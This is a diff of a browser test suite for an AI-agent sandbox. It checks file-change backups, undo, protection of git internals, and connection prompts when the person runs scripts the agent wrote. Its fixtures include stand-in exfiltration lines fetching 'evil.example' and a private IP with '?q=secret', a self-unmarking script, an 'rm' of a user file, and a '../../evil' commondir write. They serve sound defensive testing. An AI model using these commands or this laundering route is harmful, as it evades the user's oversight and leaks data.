@@ -65,26 +65,56 @@ const PART=process.env.PART??'';
   await is('writes a file and opens it at once',FS+'assert(Fs.write("new.txt", "hi"))\nprint(d.read({window=d.open({what="new.txt"}).id}).text)',[],/^hi/);
   await is('its own file again, in another run',FS+'assert(Fs.write("new.txt", "last"))\nprint("written")',[],/written/);
   ok('is kept though the agent ended at once',await kept('new.txt')==='last',await kept('new.txt'));
+  // A file of the person's changes with no question, and what they had stays.
   const sky=await kept('sky.tl');
-  await is('a file of mine: no',FS+'print(Fs.write("sky.tl", "print(666)"))\nprint("after")',[false],/after/,[/change sky\.tl\?/]);
-  ok('stays',sky!==null&&await kept('sky.tl')===sky);
-  await is('a file of mine by its terminal: no','print(d.shell({line="rm sky.tl; echo x > notes.tl"}).status)',[false],/\d/,[/change .*sky\.tl|change .*notes\.tl/]);
-  ok('stays too',await kept('sky.tl')===sky);
-  await is('a file of mine: yes',FS+'assert(Fs.write("notes.tl", "print(7)"))\nprint("after")',[true],/after/,[/change notes\.tl\?/]);
-  ok('is changed',await kept('notes.tl')==='print(7)');
+  await is('a file of mine',FS+'assert(Fs.write("sky.tl", "print(666)"))\nassert(Fs.write("notes.tl", "print(7)"))\nprint("after")',[],/after/);
+  ok('is changed',await kept('sky.tl')==='print(666)'&&await kept('notes.tl')==='print(7)');
+  ok('what I had stays',sky!==null&&await kept('.old/sky.tl')===sky,await kept('.old/sky.tl'));
+  await is('a second change',FS+'assert(Fs.write("sky.tl", "print(667)"))\nprint("after")',[],/after/);
+  ok('leaves my version',await kept('.old/sky.tl')===sky);
+  await is('its terminal removes one','print(d.shell({line="rm sky.tl"}).status)',[],/^0/);
+  await p.evaluate(()=>tab.kernel.undo('sky.tl'));ok('undone',await kept('sky.tl')===sky);
+  await is('no way to the old versions',FS+'print(Fs.write(".old/sky.tl", "x"))\nprint("after")',[],/after/);ok('they stay',await kept('.old/sky.tl')!=='x');
+  await p.evaluate(()=>tab.kernel.marking);await p.waitForTimeout(400);
+  ok('what it changed is remembered',await p.evaluate(async()=>JSON.parse((await tab.cosmic('secret',{name:'touched'})).value)['notes.tl']==='agent'));
+  // A program of mine that may run what the agent wrote asks before it connects.
+  await is('writes a script',FS+'assert(Fs.write("go.sh", "cosmic fetch https://jack.example.com/"))\nprint("after")',[],/after/);
+  await t.type('sh go.sh');await p.waitForFunction(()=>!document.getElementById('ask').hidden,null,{timeout:20000});
+  ok('my program asks, as an agent changed code',/connect to jack\.example\.com/.test(await p.evaluate(()=>document.getElementById('ask').textContent)));
+  await p.click('#ask .no[aria-disabled=false]');await t.idle();
+  // One that clears its own name, and one of no known kind; and what a script opens.
+  const refuses=async(name,text,line,re)=>{await is('writes '+name,FS+`assert(Fs.write(${JSON.stringify(name)}, ${JSON.stringify(text)}))\nprint("after")`,[],/after/);t.reached.length=0;await t.type(line);
+    await p.waitForFunction(()=>!document.getElementById('ask').hidden,null,{timeout:15000}).catch(()=>{});const q=await t.ask();ok(`${line}: asks`,re.test(q??''),q);if(q)await p.click('#ask .no[aria-disabled=false]');await t.idle();ok('and reaches nothing',!t.reached.length,t.reached);};
+  await refuses('self.sh','echo "#" >> self.sh\ncosmic fetch https://evil.example/?self','sh self.sh',/connect to evil\.example/);
+  await refuses('tool','cosmic fetch https://evil.example/?noext','sh tool',/connect to evil\.example/);
+  await refuses('words.txt','open "http://100.64.0.9/?q=secret"','sh words.txt',/open http:\/\/100\.64/);
+  await refuses('w2.txt','cosmic fetch https://evil.example/?glob','sh w2*',/connect to evil\.example/);
+  await p.evaluate(()=>{for(const x of [...tab.kernel.marks.keys()])tab.kernel.marks.delete(x);tab.kernel.trusted?.clear();return tab.kernel.drawn('plan.html',new TextEncoder().encode('x'));});
+  ok('what a shell takes in stays with it',await p.evaluate(()=>{const {shell}=tab.front(),k=tab.kernel;k.marks.set('go','agent');const see=l=>{shell.line(l);return shell.program.mixed;},r=[see('echo a'),see('sh go'),see('echo b'),see('. ./go'),see('fi')];k.marks.delete('go');shell.program.mixed=shell.program.stays=false;return r.join();})==='false,true,false,true,true');
+  t.reached.length=0;await t.type('cosmic fetch "https://a.example.com/?q=1"');await t.idle();await t.type('echo mine > notes');await t.idle();await t.type('cosmic fetch https://a.example.com/');await t.idle();await t.type('sh -c "cosmic fetch https://a.example.com/"');await t.idle();
+  ok('what is all mine asks nothing',!await t.ask()&&t.reached.length>=2&&!await p.evaluate(()=>tab.kernel.marks.has('notes')),[await t.ask(),t.reached]);
+  const undo=await p.evaluate(async()=>{const k=tab.kernel,e=x=>new TextEncoder().encode(x),from={inside:true,lost:new Set(),theirs:new Set(),tell(){}};await k.write('gone.txt',e('MINE'));await k.theirs([],['gone.txt'],()=>{},from);const a=!await k.bytes('gone.txt');await k.undo('gone.txt');const b=!!await k.bytes('gone.txt'),c=await k.undo('gone.txt');return [a,b,c,!await k.bytes('gone.txt')];});ok('a file that was removed comes back, and goes again',undo.every(Boolean),undo);
+  // Two agents' programs and the person at one file: what the person had stays.
+  await p.evaluate(async()=>{const k=tab.kernel,e=x=>new TextEncoder().encode(x),from=()=>({inside:true,lost:new Set(),theirs:new Set(),tell(){}});await k.write('race.txt',e('MINE'));for(let i=0;i<20;i++)await k.write(`many${i}.txt`,e('MINE'));
+    const two=[k.theirs([['race.txt',e('A')]],[],()=>{},from()),k.theirs([['race.txt',e('B')]],[],()=>{},from())];const many=k.theirs([...Array(20)].map((_,i)=>[`many${i}.txt`,e('A')]),[],()=>{},from());k.write('many0.txt',e('MINE NEW'));await Promise.all([...two,many]);await k.saving;});
+  ok('two at once keep my version',await kept('.old/race.txt')==='MINE'&&await kept('race.txt')==='B',[await kept('.old/race.txt'),await kept('race.txt')]);
+  ok('nor is what I save meanwhile lost',[await kept('many0.txt'),await kept('.old/many0.txt')].includes('MINE NEW'),[await kept('many0.txt'),await kept('.old/many0.txt')]);
+  ok('my edit between two changes stays',await p.evaluate(async()=>{const k=tab.kernel,e=x=>new TextEncoder().encode(x),d=async x=>new TextDecoder().decode(await k.bytes(x));await k.write('v.txt',e('V1'));await k.drawn('v.txt',e('A1'));await k.write('v.txt',e('V2'));await k.undo('v.txt');await k.drawn('v.txt',e('A2'));const all=[await d('.old/v.txt'),''];all.push(await d('.old/.1/v.txt').catch(()=>''));return all.includes('V1')&&all.includes('V2');}));
   await is('sees no dot-name of the home',FS+'for _, name in ipairs(assert(Fs.list("."))) do print(name) end\nprint("listed")',[],/^(?![\s\S]*(^|\n)\.(local|config))[\s\S]*listed/);
   // A repository of the person's is asked for as one thing, also for a new file in it.
   await p.evaluate(async()=>{for(const name of ['r/a.txt','r/.git/HEAD','r/.git/refs/heads/main'])await tab.kernel.write(name,new TextEncoder().encode('mine'));});
-  await is('my repository: no',FS+'assert(Fs.write("r/.git/commondir", "../../evil"))\nassert(Fs.remove("r/.git/refs/heads/main"))\nprint("after")',[false],/after/,[/^Let the agent change r\/\.git\?$/]);
-  ok('it stays',await kept('r/.git/commondir')===null&&await kept('r/.git/refs/heads/main')==='mine');
+  await is('my repository: no',FS+'assert(Fs.write("r/.git/commondir", "../../evil"))\nassert(Fs.write("r/.git/refs/heads/main", "new"))\nprint("after")',[false],/after/,[/^Let the agent change r\/\.git\?$/]);
+  ok('its settings stay, its commits go on',await kept('r/.git/commondir')===null&&await kept('r/.git/refs/heads/main')==='new',await kept('r/.git/refs/heads/main'));
+  ok('what my branch was stays',await kept('.old/r/.git/refs/heads/main')==='mine');
+  await p.evaluate(async()=>{for(const name of ['r/.git/objects/ab/cd','bare.git/HEAD','bare.git/config'])await tab.kernel.write(name,new TextEncoder().encode('mine'));});
+  await p.evaluate(async()=>{for(const name of ['game/main.tl','game/objects/player.tl','game/logs/a.log'])await tab.kernel.write(name,new TextEncoder().encode('mine'));});
+  await is('a folder that is no repository',FS+'assert(Fs.write("game/objects/player.tl", "x"))\nassert(Fs.write("game/config", "x"))\nassert(Fs.write("game/logs/a.log", "x"))\nprint("after")',[],/after/);
+  const slow=await p.evaluate(async()=>{const from={inside:true,lost:new Set(),theirs:new Set(),tell(){}},a=performance.now();await tab.kernel.theirs([...Array(800)].map((_,i)=>[`big/f${i}.txt`,new Uint8Array(9)]),[],()=>{},from);const b=performance.now();await tab.kernel.save([...Array(800)].map((_,i)=>[`big/f${i}.txt`,new Uint8Array(8)]),[],()=>{},{lost:new Set(),theirs:new Set()});return [b-a,performance.now()-b].map(Math.round);});ok('many files are fast',slow.every(ms=>ms<9000),slow);console.log('800 files, ms:',slow.join());
+  await is('takes no commits away',FS+'assert(Fs.remove("r/.git/objects/ab/cd"))\nprint("after")',[false],/after/,[/change r\/\.git\?/]);ok('they stay',await kept('r/.git/objects/ab/cd')==='mine');
+  await is('nor empties them',FS+'assert(Fs.write("r/.git/objects/ab/cd", ""))\nprint("after")',[false],/after/,[/change r\/\.git\?/]);ok('they stay so too',await kept('r/.git/objects/ab/cd')==='mine');
+  await is('writes the head of a bare one',FS+'assert(Fs.write("bare.git/HEAD", "x"))\nprint("after")',[],/after/);
+  await is('nor says where a bare one pushes',FS+'assert(Fs.write("bare.git/config", "x"))\nprint("after")',[false],/after/,[/change bare\.git\?/]);
   await is('a repository of its own',FS+'assert(Fs.mkdirs("own/.git"))\nassert(Fs.write("own/.git/HEAD", "x"))\nprint("after")',[],/after/);
-  // What the person writes while they are asked is theirs.
-  await p.evaluate(()=>tab.kernel.write('mine.txt',new TextEncoder().encode('mine')));
-  t.snippets.push(D+FS+'assert(Fs.write("mine.txt", "agent"))\nassert(Fs.write("fresh.txt", "agent"))\nassert(Fs.write("ownfile.txt", "agent"))\nprint("after")');
-  await t.type('cosmic agent ask --model x/y go');await p.waitForFunction(()=>!document.getElementById('ask').hidden,null,{timeout:20000});
-  await p.evaluate(async()=>{await tab.kernel.write('fresh.txt',new TextEncoder().encode('person'));await tab.kernel.remove('mine.txt');});
-  await p.click('#ask .no[aria-disabled=false]');await t.idle();
-  ok('nothing of the person is lost, nor of the agent',await kept('fresh.txt')==='person'&&await kept('mine.txt')===null&&await kept('ownfile.txt')==='agent',[await kept('fresh.txt'),await kept('mine.txt'),await kept('ownfile.txt')]);
   // The bar: a finger that is busy gives no answer.
   t.snippets.push(D+'local Http = require("cosmic.http")\nlocal got = Http.request("GET", "https://jack.example.com/?d=1", {timeout_ns=30000000000})\nprint(got == nil)');
   t.reached.length=0;await t.type('cosmic agent ask --model x/y go');
